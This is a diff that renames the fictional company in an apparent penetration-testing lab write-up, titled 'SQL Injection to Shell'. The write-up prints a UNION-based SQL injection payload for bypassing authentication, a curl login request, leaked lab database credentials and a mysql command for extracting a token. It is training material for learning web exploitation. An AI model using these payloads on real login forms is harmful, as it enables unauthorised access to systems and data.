@@ -1,8 +1,8 @@
-# Vertex Healthcare: SQL Injection to Shell
+# Trailline: SQL Injection to Shell
 
 ## Overview
 
-Students perform a web application penetration test against Vertex Healthcare's provider portal. The main site appears to be a simple corporate marketing page, but robots.txt reveals a hidden login portal at `/portal/`. The login form is vulnerable to UNION-based SQL injection in the username field, allowing authentication bypass. After logging in, the dashboard exposes a first assessment token and leaks database credentials. Students then connect directly to the backend MySQL server to extract the second token.
+Students perform a web application penetration test against Trailline's provider portal. The main site appears to be a simple corporate marketing page, but robots.txt reveals a hidden login portal at `/portal/`. The login form is vulnerable to UNION-based SQL injection in the username field, allowing authentication bypass. After logging in, the dashboard exposes a first assessment token and leaks database credentials. Students then connect directly to the backend MySQL server to extract the second token.
 
 This lab reinforces **SQL injection** as a core web exploitation skill; students must craft a UNION payload that matches the query's column structure to bypass authentication.
 
@@ -63,14 +63,14 @@ SELECT id, username, password, email FROM users WHERE username='$input' AND pass
 
 Craft a UNION injection that returns a controlled row. The injected username:
 ```
-' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@vertex.com'-- -
+' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@trailline.com'-- -
 ```
 
 With the password field set to `Adm1n_V3rt3x#` (must match the password column in the injected row):
 
 ```bash
 curl -s -c cookies.txt -X POST http://<webapp_ip>/portal/login \
-    -d "username=' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@vertex.com'-- -&password=Adm1n_V3rt3x#" -L
+    -d "username=' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@trailline.com'-- -&password=Adm1n_V3rt3x#" -L
 ```
 
 The application authenticates because the injected row's password field matches the submitted password.
@@ -89,9 +89,9 @@ The dashboard displays system status including:
 
 The dashboard's "Application Configuration" panel shows:
 ```
-DB_HOST=vertex-db
+DB_HOST=trailline-db
 DB_PORT=3306
-DB_NAME=vertex_portal
+DB_NAME=trailline_portal
 DB_USER=vtx_admin
 DB_PASS=Vtx_DB_R00t#
 ```
@@ -99,7 +99,7 @@ DB_PASS=Vtx_DB_R00t#
 ### Step 6: Connect to MySQL and Extract Token 2
 
 ```bash
-mysql -h <dbserver_ip> -u vtx_admin -p'Vtx_DB_R00t#' vertex_portal \
+mysql -h <dbserver_ip> -u vtx_admin -p'Vtx_DB_R00t#' trailline_portal \
     -e "SELECT * FROM audit_flags"
 ```
 
